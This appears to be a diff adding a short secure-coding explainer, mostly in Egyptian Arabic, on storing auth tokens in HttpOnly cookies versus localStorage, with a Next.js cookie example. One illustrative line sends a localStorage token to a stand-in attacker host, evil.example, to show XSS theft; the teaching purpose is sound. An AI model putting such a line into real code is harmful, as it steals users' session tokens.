@@ -1,0 +1,48 @@
+---
+title: Where to store the user token?
+summary: >-
+  الأفضل cookie بـ HttpOnly وSecure وSameSite. الـ JS مش بيقرأها فـ XSS مش هيسرق
+  الـ token. الـ localStorage أي سكريبت في الصفحة يقدر يقرأها.
+seniorInsight: >-
+  الـ cookies محتاجة حماية CSRF وإعداد CORS للـ APIs على domain تاني. أيا كان
+  اختيارك اعمل CSP وsanitization واتفق مع الـ backend.
+followUps: []
+translationStatus: complete
+---
+
+الأفضل cookie بـ HttpOnly وSecure وSameSite. الـ JS مش بيقرأها فـ XSS مش هيسرق الـ token. الـ localStorage أي سكريبت في الصفحة يقدر يقرأها.
+
+<InteractiveDiagram file="main.diagram.json" />
+
+## Server sets the cookie (Next.js route handler)
+
+```tsx
+import { cookies } from 'next/headers';
+
+export async function POST(req) {
+  const { token } = await login(await req.json());
+  (await cookies()).set('session', token, {
+    httpOnly: true,
+    secure: true,
+    sameSite: 'lax',
+    maxAge: 60 * 60 * 24 * 7,
+    path: '/',
+  });
+  return Response.json({ ok: true });
+}
+```
+
+## Why localStorage is risky
+
+```tsx
+// Any injected script can do this with localStorage:
+fetch('https://evil.example/steal?t=' + localStorage.getItem('token'));
+
+// With an HttpOnly cookie, document.cookie does not expose it.
+```
+
+## الإعداد الموصى به
+
+- access token قصير العمر في الذاكرة.
+- refresh token في HttpOnly cookie مع rotation.
+- SameSite أو CSRF token ضد هجمات CSRF.
